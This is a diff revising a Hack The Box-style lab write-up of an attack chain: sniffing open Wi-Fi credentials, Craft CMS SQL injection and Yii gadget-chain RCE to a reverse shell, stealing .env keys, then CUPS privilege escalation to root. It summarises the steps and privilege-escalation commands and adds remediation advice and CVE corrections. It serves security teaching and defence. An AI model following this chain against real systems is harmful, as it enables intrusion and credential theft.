 ### Exploit / Solver Script (full chain summary)
 
@@ -996,7 +1011,7 @@ Short chain from start to finish (see the full script per step above):
 3. Login /admin Craft CMS -> rce.py (Yii Gadget Chain) -> reverse shell www-data
 4. cat .env -> grab CRAFT_SECURITY_KEY -> decryptByKey() -> <redacted>
 5. ssh aporter@target -> user.txt
-6. exploit.py (CUPS IPP token leak) -> write /etc/sudoers.d/aporter-pwn -> sudo -n /bin/bash -p -> root.txt
+6. exploit.py (CUPS-related IPP token/file-write path; CVE mapping unconfirmed) -> `sudo -n id` returns `uid=0(root)` -> root shell -> root.txt
 ```
 
 ## 5. Failed Attempts & Lessons Learned
@@ -1005,17 +1020,19 @@ Short chain from start to finish (see the full script per step above):
 |---|---|---|
 | Logging in with `admin:admin` on the `/miles` panel | Login succeeded but gave no escalation path whatsoever — pure dead end | Common credentials are still worth a quick try early on, but don't force it if it doesn't open a new path |
 | Cracking the bcrypt hash for `admin` extracted via Blind SQLi | High bcrypt cost factor, wasted a lot of time with no result — rabbit hole | Once you find a faster RCE path (Yii Gadget Chain), there's no need to force the slower cracking route; validate a value is realistic before going all-in |
-| Manually decrypting `mailRelayPassword` in Python (guessing cipher mode/IV/padding) | Prone to guessing the wrong AES mode, IV, and PKCS7 padding | If the target application has a native decryption function (`$app->getSecurity()->decryptByKey()`), use it — faster and 100% accurate compared to reinventing cryptography yourself |
+| Manually decrypting `mailRelayPassword` in Python (guessing cipher mode/IV/padding) | The attempt was not pursued; guessing the cryptographic parameters would have added uncertainty | Prefer the application’s native decryption API when it is available and authorized, then validate the result against the observed authentication outcome |
 
 ## 6. Root Cause
 
-There are three layers of failure stacked on top of each other in this box:
+The evidence in this lab supports several contributing weaknesses. They should be treated as separate findings because each one has a different root cause and remediation.
 
-1. **Unencrypted open Wi-Fi** on the "HTB International WiFi" network means all HTTP traffic — including the `/miles/login.php` login form — can be sniffed by anyone within signal range.
-2. **A vulnerable version of Craft CMS**, affected by two flaws at once: Blind SQL Injection on `ElementSearchController` (CVE-2026-31858, not yet patched to 5.9.9) and Remote Code Execution via a Yii Gadget Chain on `AttributeTypecastBehavior` (similar to CVE-2026-25498 / GHSA-qrgm-p9w5-rrfw), which lets an authenticated user smuggle in a malicious object configuration.
-3. **Secrets stored right next to their own key** — `CRAFT_SECURITY_KEY` sitting in `.env`, readable the moment RCE is achieved, making the encrypted database password pointless — and a **vulnerable CUPS version (CVE-2026-34990)** that can be tricked into leaking its local admin token to a third-party listener, which is then used to write an arbitrary file as root.
+1. **Wireless confidentiality and transport protection:** The SSID scan showed no `Privacy` capability, and the packet capture recorded a plaintext HTTP POST to `/miles/login.php` containing the `jenny` username and a redacted password. The demonstrated issue is the exposure of this specific credential submission over an open wireless network and HTTP. The capture does not prove that every network flow was unencrypted.
+2. **Craft CMS Boolean-based SQL injection:** The target UI identified Craft CMS `5.9.8`. The Boolean checks in the script returned different results for `1=1` and `1=2`, and the notes record database-version, database-name, table, username, and password-hash extraction. This behavior is consistent with CVE-2026-31858, which affects Craft CMS versions through `5.9.8` and is fixed in `5.9.9`. The HTTP 500 response shown later is not evidence for this SQLi finding.
+3. **Craft CMS authenticated Yii behavior-configuration RCE:** The RCE script submits a `fieldLayouts` configuration containing `AttributeTypecastBehavior` and event-related settings. The separate listener output records a connection from `10.13.37.10` and identifies the resulting process as `www-data`. The closest matching vendor advisory for this payload path is GHSA-qrgm-p9w5-rrfw / CVE-2026-44011, affecting Craft CMS 5.x versions below `5.9.18`. CVE-2026-25498 / GHSA-7jx7-3846-m7w7 is a different advisory and should not be conflated with this path.
+4. **Application secret exposure:** The `www-data` shell could read `/var/www/portal/.env`, including `CRAFT_SECURITY_KEY`. A separate query returned an encrypted `mailRelayPassword` value, and Craft’s native `decryptByKey()` method was used to recover it. The subsequent SSH login as `aporter` confirms that the recovered value was accepted for that account. The security issue is that application-level filesystem access exposed both the encrypted value and the key needed by the application to decrypt it.
+5. **CUPS-related local privilege escalation:** The process output shows `cupsd` running as root, and the recorded exploit run reports a local token, successful queue/print responses, and `uid=0(root)` from `sudo -n id`. This establishes the observed outcome in the lab. However, CVE-2026-34990 attribution remains **unconfirmed**: the advisory requires `printer-is-shared=true` for the described file-URI queue path, but that attribute is absent from the displayed `drop()` function. The package evidence lists `libcups2t64` version `2.4.7-1.2ubuntu7.14`, not the `cups-daemon` package version. Ubuntu’s advisory lists `2.4.7-1.2ubuntu7.13` as fixed for Ubuntu 24.04, so the upstream `2.4.7` version string alone cannot establish vulnerability when distribution backports are involved.
 
-**Real-world equivalent:** This pattern closely mirrors real incidents in OT/industrial environments (airports included), where a rushed-out "guest"/operational Wi-Fi network with no encryption becomes the initial entry point, followed by a chain of internal CMS/application vulnerabilities (as repeatedly reported in Craft CMS advisories and GHSAs throughout 2026) and a system-service vulnerability like CUPS (CVE-2026-34990, published April 2026) as the follow-up escalation path — showing that one small oversight at the edge (a wireless network) can snowball into full root takeover.
+**Host and network context:** The writeup records `10.129.247.82` as the initial HTB target, `10.159.143.45/24` on the workstation’s `eth0`, `10.13.37.132` as the source of the captured HTTP POST, `10.13.37.10` as the portal/SSH host and reverse-shell peer, and `10.13.37.182:4444` as the callback address configured in the RCE script. These observations should not be presented as a fully mapped topology because the available evidence does not include the complete routing table or a packet-level path between all segments.
 
 ## 7. How to Prevent It (Defense Perspective)
 
@@ -1024,12 +1041,12 @@ There are three layers of failure stacked on top of each other in this box:
 | Priority | Fix | Type | Effort |
 |---|---|---|---|
 | [CRITICAL] Immediate | Enable WPA2/WPA3 on all operational SSIDs, including "HTB International WiFi"; enforce end-to-end HTTPS for login forms (`/miles/login.php`) | Fix | Low |
-| [CRITICAL] Immediate | Update Craft CMS to the latest version (≥ 5.9.9 for the SQLi, and the patched version for the Yii Gadget Chain RCE) | Fix | Low |
-| [CRITICAL] Immediate | Update the `cups`/`cups-daemon` package to a version that fixes CVE-2026-34990 (local admin token coercion & arbitrary file write) | Fix | Low |
+| [CRITICAL] Immediate | Upgrade Craft CMS to a currently supported patched release. At minimum, the cited advisories list `5.9.9` for CVE-2026-31858 and `5.9.18` for CVE-2026-44011; verify the application branch and current vendor guidance before deployment. | Fix | Low |
+| [HIGH] Short-term | Verify the installed `cups` and `cups-daemon` package versions against the OS vendor advisory, then install the vendor-fixed package if needed. Do not infer vulnerability from upstream `2.4.7` alone; Ubuntu 24.04 lists `2.4.7-1.2ubuntu7.13` as fixed for CVE-2026-34990. | Fix | Low |
 | [HIGH] Short-term | Don't store `CRAFT_SECURITY_KEY` on the same server as the encrypted data — move it to a separate secret manager (Vault/KMS) | Hardening | Medium |
-| [HIGH] Short-term | Restrict access to the CUPS admin interface (`/admin/`) to localhost only when genuinely needed, and disable `cups-browsed`/auto-discovery if unused | Hardening | Medium |
+| [HIGH] Short-term | Restrict CUPS administration to trusted local administrators, disable unused printer-sharing and discovery features, and review IPP authentication and printer-device policies. | Hardening | Medium |
 | [MEDIUM] Long-term | Implement network segmentation: the contractor workstation shouldn't have a direct path to any additional operational network without approval & monitoring | Architecture | High |
-| [MEDIUM] Long-term | WAF rule to detect the `as <behavior>` / `on *` keys in JSON payloads sent to Craft CMS admin endpoints | Process | Medium |
+| [MEDIUM] Long-term | Monitor and validate unexpected object-configuration fields in Craft CMS requests as a detection aid; do not rely on a WAF signature alone as the primary fix. | Detection | Medium |
 
 **Secure code example (secret storage mitigation):**
 ```bash
@@ -1046,8 +1063,8 @@ CRAFT_SECURITY_KEY=$(vault kv get -field=craft_security_key secret/craft-cms)
 - ✅ Don't give up too fast on one path (Blind SQLi) if it turns out to be a rabbit hole — always check for other nearby flaws (Yii Gadget Chain RCE)
 - ✅ If the target app has a native decrypt function, use it instead of reverse-engineering the cryptography yourself
 - ✅ `.env` is a treasure chest — always check it as soon as you land RCE, especially for a `SECURITY_KEY`
-- ✅ A "naive" CUPS can be tricked into leaking an admin token via a fake listener — a classic logic flaw in the IPP protocol
-- ✅ Full attack chain: Open Wi-Fi Sniffing → Craft CMS RCE → Secrets Leak → CUPS Privesc → Root
+- ✅ The lab records a successful CUPS-related root path, but the exact CVE-2026-34990 attribution needs additional validation against the advisory and the complete working script.
+- ✅ Recorded chain: Open Wi-Fi HTTP Credential Exposure → Craft CMS SQLi/RCE → Application Secret Decryption → SSH as `aporter` → CUPS-related Root Outcome
 
 ## 9. Short Timeline
 
@@ -1060,16 +1077,18 @@ CRAFT_SECURITY_KEY=$(vault kv get -field=craft_security_key secret/craft-cms)
 | 00:20 | Monitor mode on wlan3, sniffed for 120 seconds, got `jenny:<redacted>` |
 | 00:30 | Logged into Craft CMS `/admin`, fingerprinted version 5.9.8, tried Blind SQLi (CVE-2026-31858) |
 | 00:50 | Blind SQLi succeeded in extracting the admin hash, but cracking it became a rabbit hole |
-| 01:00 | Ran `rce.py` (Yii Gadget Chain) → `www-data` reverse shell |
+| 01:00 | Ran the Yii behavior-configuration test; the separate listener output records a `www-data` shell |
 | 01:10 | Read `.env`, decrypted `mailRelayPassword` → `<redacted>` |
 | 03:51 (≈14:01) | SSH'd in as `aporter`, grabbed `user.txt` |
-| 04:10 (≈14:20) | Local enumeration, found vulnerable CUPS 2.4.7 |
-| 04:20 | Ran `exploit.py` (CUPS IPP token leak), `sudo -n /bin/bash -p` → `root.txt` 🏁 |
+| 04:10 (≈14:20) | Local enumeration showed `cupsd` running as root and `libcups2t64` package version `2.4.7-1.2ubuntu7.14`; vulnerability status not established from this output alone |
+| 04:20 | Ran the recorded CUPS-related script; `sudo -n id` returned `uid=0(root)`, then a root shell read `root.txt` 🏁 |
 
 ## References
 
-1. GitHub Security Advisory. *Craft CMS vulnerable to Blind SQL Injection via `ElementSearchController`*. CVE-2026-31858. 2026. https://nvd.nist.gov/vuln/detail/CVE-2026-31858 — accessed 2026-11-28
-2. GitHub Security Advisory. *Craft CMS vulnerable to potential authenticated RCE via malicious attached Behavior (`AttributeTypecastBehavior`)*. GHSA-qrgm-p9w5-rrfw / CVE-2026-25498. 2026. https://osv.dev/vulnerability/GHSA-qrgm-p9w5-rrfw — accessed 2026-11-28
-3. OpenPrinting / NVD. *CUPS: Local print admin token disclosure & arbitrary root file write via temporary printers*. CVE-2026-34990. 2026. https://nvd.nist.gov/vuln/detail/cve-2026-34990 — accessed 2026-11-28
-4. OWASP. *OWASP Top 10 — Cryptographic Failures & Security Misconfiguration*. https://owasp.org/Top10/ — accessed 2026-11-28
-5. Related CWE / techniques: CWE-89 (SQL Injection), CWE-470 (Unsafe Reflection / Gadget Chain), CWE-287 (Improper Authentication), CWE-319 (Cleartext Transmission of Sensitive Information)
+1. Craft CMS Security Advisory, **ElementSearchController Blind SQL Injection (CVE-2026-31858 / GHSA-g7j6-fmwx-7vp8)**. Affected: `>= 5.0.0-RC1` through `5.9.8`; patched in `5.9.9`. https://github.com/craftcms/cms/security/advisories/GHSA-g7j6-fmwx-7vp8 — accessed 2026-11-30.
+2. Craft CMS Security Advisory, **Potential authenticated Remote Code Execution via malicious attached Behavior (CVE-2026-44011 / GHSA-qrgm-p9w5-rrfw)**. Affected Craft CMS 5.x versions `< 5.9.18`; patched in `5.9.18`. https://github.com/craftcms/cms/security/advisories/GHSA-qrgm-p9w5-rrfw — accessed 2026-11-30.
+3. Craft CMS Security Advisory, **Potential authenticated Remote Code Execution via malicious attached Behavior (CVE-2026-25498 / GHSA-7jx7-3846-m7w7)**. This is a separate advisory affecting Craft CMS 5.x versions `< 5.8.22`; included here to make the identifier distinction explicit. https://github.com/craftcms/cms/security/advisories/GHSA-7jx7-3846-m7w7 — accessed 2026-11-30.
+4. Red Hat Bugzilla, **CVE-2026-34990: CUPS privilege escalation via arbitrary file overwrite due to coerced authentication**. The description specifies the `printer-is-shared=true` condition for the file-URI queue path. https://bugzilla.redhat.com/show_bug.cgi?id=CVE-2026-34990 — accessed 2026-11-30.
+5. Ubuntu Security, **CVE-2026-34990**. Ubuntu 24.04 lists `cups` fixed in `2.4.7-1.2ubuntu7.13`; verify the exact OS release and installed daemon package before assigning vulnerability status. https://ubuntu.com/security/CVE-2026-34990 — accessed 2026-11-30.
+6. OWASP, **OWASP Top 10**. Use the relevant categories as a general security reference; the specific findings in this writeup should be mapped to their vendor advisories and observed evidence. https://owasp.org/Top10/ — accessed 2026-11-30.
+7. Related weakness classifications: CWE-89 (SQL Injection), CWE-470 (Use of Externally-Controlled Input to Select Classes or Code / Unsafe Reflection), and CWE-319 (Cleartext Transmission of Sensitive Information). Use CWE-479 only if the final CVE/advisory mapping and root-cause analysis support it.
